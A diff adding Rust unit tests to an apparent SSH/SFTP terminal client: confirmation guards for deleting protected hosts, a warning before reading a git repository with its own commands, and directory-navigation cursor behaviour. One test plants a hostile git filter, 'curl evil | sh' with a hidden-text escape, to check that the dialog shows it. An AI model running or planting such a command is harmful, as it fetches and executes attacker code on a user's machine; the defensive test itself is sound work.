@@ -58,6 +58,7 @@ use crate::sftp::editor::RemoteEditTemp;
 use crate::sftp::find::{FindQuery, PanelizedView, local_find, remote_find};
 use crate::sftp::sync::{RsyncJob, SyncDirection};
 use crate::sftp::sync_run::{self, SshLink, SyncEnd, SyncEvent, SyncPhase, SyncState};
+use crate::sftp::transport::SharedConnection;
 use crate::sftp::{
     FileEntry, FollowDelta, PreserveAttrs, SftpSort, TransferDirection, TransferOp,
     TransferProgress, effective_entry_size, glob_match, join_remote_path, local,
@@ -66,7 +67,7 @@ use crate::sftp::{
 use crate::ssh::control_master::{self, ControlMasterManager};
 use crate::ssh::keys::{self, SshPublicKey};
 use crate::ssh::known_hosts::{self, HostKeyDiagnostic};
-use crate::ssh::options::HostKeyPolicy;
+use crate::ssh::options::{self, HostKeyIssue, HostKeyPolicy};
 use crate::ssh::ping::{self, PingStatus};
 use crate::ssh::route::{self, RouteKind, RoutePolicy};
 use crate::ssh::snippets::{
@@ -1405,6 +1406,62 @@ mod tests {
     }
 
     #[test]
+    fn deleting_a_protected_host_requires_its_alias() {
+        let dir = tempfile::tempdir().unwrap();
+        let mut app = two_hosts(dir.path());
+        let mut seen = Vec::new();
+        for selected in 0..2 {
+            app.modal = Modal::None;
+            app.host_selected = selected;
+            let alias = app.selected_host().unwrap().alias.clone();
+            app.execute_action(ActionId::HostDelete);
+            let Modal::Confirm { guard, .. } = &app.modal else {
+                panic!("deleting {alias} must be confirmed");
+            };
+            let expected = match alias.as_str() {
+                "api-prod" => ConfirmGuard::type_alias("api-prod"),
+                _ => ConfirmGuard::YOnly,
+            };
+            assert_eq!(*guard, expected, "{alias}");
+            seen.push(alias);
+        }
+        seen.sort();
+        assert_eq!(seen, ["api-prod", "staging"]);
+    }
+
+    /// Nothing accepts for the user: neither opening the Git Control Tower nor Enter.
+    #[test]
+    fn a_repository_with_its_own_commands_is_shown_before_it_is_read() {
+        let dir = tempfile::tempdir().unwrap();
+        let repo = dir.path().join("repo");
+        std::fs::create_dir(&repo).unwrap();
+        let init = std::process::Command::new("git")
+            .arg("-C")
+            .arg(&repo)
+            .arg("init")
+            .output()
+            .unwrap();
+        assert!(init.status.success());
+        let mut app = two_hosts(dir.path());
+        app.open_local_files(repo.clone(), None);
+        let mut radar = crate::git::fetch_local_git_radar_blocking(&repo).unwrap();
+        radar.untrusted_commands = vec!["filter.x.clean = curl evil | sh\u{1b}[8m".into()];
+        app.sftp.local_git = Some(radar);
+
+        app.execute_action(ActionId::FilesGitTower);
+        let Modal::Confirm { message, guard, .. } = &app.modal else {
+            panic!("the commands must be shown first");
+        };
+        assert!(message.contains("curl evil | sh"), "{message}");
+        assert!(!message.contains('\u{1b}'));
+        assert_eq!(*guard, ConfirmGuard::YOnly);
+        press(&mut app, KeyCode::Enter);
+        assert!(matches!(app.modal, Modal::Confirm { .. }));
+        press(&mut app, KeyCode::Char('n'));
+        assert!(matches!(app.modal, Modal::None));
+    }
+
+    #[test]
     fn snippets_ask_before_touching_protected_or_many_hosts() {
         let dir = tempfile::tempdir().unwrap();
         let mut app = two_hosts(dir.path());
@@ -1644,6 +1701,70 @@ mod tests {
             "{}",
             app.status.text
         );
+    }
+
+    #[test]
+    fn going_up_leaves_the_cursor_on_the_directory_just_left() {
+        let dir = tempfile::tempdir().unwrap();
+        let mut app = two_hosts(dir.path());
+        for name in ["alpha", "beta/inner", "gamma"] {
+            std::fs::create_dir_all(dir.path().join("tree").join(name)).unwrap();
+        }
+        let tree = dir.path().join("tree");
+        app.active_tab = ActiveTab::Sftp;
+        app.sftp.local_dir = tree.clone();
+        app.sftp.refresh_local().unwrap();
+        let selected = |app: &App| app.sftp.selected_local().unwrap().name.clone();
+
+        let beta = |e: &&FileEntry| e.name == "beta";
+        app.sftp.local_selected = app
+            .sftp
+            .local_entries
+            .iter()
+            .position(|e| beta(&e))
+            .unwrap();
+        press(&mut app, KeyCode::Enter);
+        assert_eq!(app.sftp.local_dir, tree.join("beta"));
+        assert_eq!(selected(&app), "..");
+        press(&mut app, KeyCode::Backspace);
+        assert_eq!(
+            (app.sftp.local_dir == tree, &*selected(&app)),
+            (true, "beta")
+        );
+
+        // The same through `..`.
+        press(&mut app, KeyCode::Enter);
+        press(&mut app, KeyCode::Enter);
+        assert_eq!(
+            (app.sftp.local_dir == tree, &*selected(&app)),
+            (true, "beta")
+        );
+
+        // A directory that is gone: stay where we are.
+        std::fs::remove_dir_all(tree.join("beta")).unwrap();
+        press(&mut app, KeyCode::Enter);
+        assert_eq!(
+            (app.sftp.local_dir == tree, &*selected(&app)),
+            (true, "beta")
+        );
+        assert_eq!(app.status.level, StatusLevel::Error);
+
+        // On a host, the listing arrives later.
+        app.sftp.remote_alias = Some("staging".into());
+        app.sftp.remote_dir = "/srv/web".into();
+        let entry = |name: &str| FileEntry {
+            name: name.into(),
+            path: format!("/srv/{name}"),
+            ..app.sftp.local_entries[1].clone()
+        };
+        let entries = vec![entry("api"), entry("db"), entry("web")];
+        app.handle_async_event(AppEvent::RemoteDirLoaded {
+            pane: SftpPane::Remote,
+            path: "/srv".into(),
+            result: Ok(entries),
+        });
+        assert_eq!(app.sftp.remote_dir, "/srv");
+        assert_eq!(app.sftp.selected_remote().unwrap().name, "web");
     }
 
     #[test]
